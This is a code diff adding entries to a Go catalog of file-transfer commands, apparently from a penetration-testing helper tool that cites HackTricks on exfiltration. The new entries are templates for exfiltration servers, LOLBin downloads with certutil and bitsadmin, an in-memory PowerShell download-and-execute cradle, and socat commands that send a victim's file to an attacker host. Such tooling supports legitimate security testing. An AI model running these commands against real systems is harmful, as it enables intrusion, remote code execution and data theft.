@@ -93,7 +93,7 @@ var fileTransferCatalog = []Tool{
 	},
 	{
 		Name: "lin dl: scp (pull)", Binary: "scp {USER}@{LHOST}:{REMOTE} .", Category: "download: linux",
-		Desc:  "Pull a file over SSH from another host",
+		Desc: "Pull a file over SSH from another host",
 		Flags: []Flag{
 			ftUser(), ftLHOST(),
 			{Flag: "{REMOTE}", Name: "Remote path", Kind: KindString, Required: true,
@@ -111,7 +111,7 @@ var fileTransferCatalog = []Tool{
 	},
 	{
 		Name: "lin ul: scp (push)", Binary: "scp {FILE} {USER}@{LHOST}:{DEST}", Category: "upload: linux",
-		Desc:  "Push a local file to another host over SSH",
+		Desc: "Push a local file to another host over SSH",
 		Flags: []Flag{
 			ftFile(), ftUser(), ftLHOST(),
 			{Flag: "{DEST}", Name: "Destination path", Kind: KindString, Required: true,
@@ -265,6 +265,65 @@ var fileTransferCatalog = []Tool{
 		Category: "encode",
 		Desc:     "Decrypt a file produced by the openssl encrypt command above",
 		Flags:    []Flag{ftFile(), ftOutfile()},
+	},
+
+	// ── Attacker: serve files, more options (HackTricks: Exfiltration) ───────
+	{
+		Name: "serve: goshs (upload)", Binary: "goshs -p {PORT} -u", Category: "serve",
+		Desc:  "Go static server with a built-in upload page, auth and TLS — the modern exfil workhorse",
+		Flags: []Flag{ftPort("8000")},
+	},
+	{
+		Name: "serve: updog", Binary: "updog -p {PORT}", Category: "serve",
+		Desc:  "SimpleHTTPServer upgrade with uploads and optional basic auth (pip install updog)",
+		Flags: []Flag{ftPort("9090")},
+	},
+	{
+		Name: "croc: send", Binary: "croc send {FILE}", Category: "serve",
+		Desc:  "End-to-end encrypted P2P transfer — prints a code phrase the other side runs 'croc' with",
+		Flags: []Flag{ftFile()},
+	},
+	{
+		Name: "croc: receive", Binary: "croc {CODE}", Category: "lin download",
+		Desc: "Receive a croc transfer using the code phrase printed by 'croc send'",
+		Flags: []Flag{
+			{Flag: "{CODE}", Name: "Code phrase", Kind: KindString, Required: true,
+				Placeholder: "1234-word-word-word", Desc: "The code phrase from the sender"},
+		},
+	},
+
+	// ── Windows victim: LOLBin downloads (HackTricks: Exfiltration) ──────────
+	{
+		Name: "win dl: certutil", Binary: "certutil -urlcache -split -f {URL} {OUTFILE}", Category: "win download",
+		Desc:  "Download a file on Windows with the signed certutil LOLBin",
+		Flags: []Flag{ftURL(), ftOutfile()},
+	},
+	{
+		Name: "win dl: powershell IWR", Binary: `powershell -c "iwr {URL} -OutFile {OUTFILE}"`, Category: "win download",
+		Desc:  "PowerShell Invoke-WebRequest download (PS 3.0+)",
+		Flags: []Flag{ftURL(), ftOutfile()},
+	},
+	{
+		Name: "win dl: powershell cradle", Binary: `powershell -nop -c "IEX(New-Object Net.WebClient).DownloadString('{URL}')"`, Category: "win download",
+		Desc:  "In-memory download-and-execute cradle (no file touches disk)",
+		Flags: []Flag{ftURL()},
+	},
+	{
+		Name: "win dl: bitsadmin", Binary: "bitsadmin /transfer job /download /priority normal {URL} {OUTFILE}", Category: "win download",
+		Desc:  "Download via the Background Intelligent Transfer Service LOLBin",
+		Flags: []Flag{ftURL(), ftOutfile()},
+	},
+
+	// ── socat point-to-point transfer (HackTricks: Exfiltration) ─────────────
+	{
+		Name: "socat: receive (listener)", Binary: "socat -u TCP-LISTEN:{PORT},reuseaddr OPEN:{OUTFILE},creat", Category: "nc / socat",
+		Desc:  "Listen and write the incoming stream to a file (attacker side)",
+		Flags: []Flag{ftPort("9000"), ftOutfile()},
+	},
+	{
+		Name: "socat: send", Binary: "socat -u FILE:{FILE} TCP:{LHOST}:{PORT}", Category: "nc / socat",
+		Desc:  "Send a file to a waiting socat listener (victim side)",
+		Flags: []Flag{ftFile(), ftLHOST(), ftPort("9000")},
 	},
 }
 
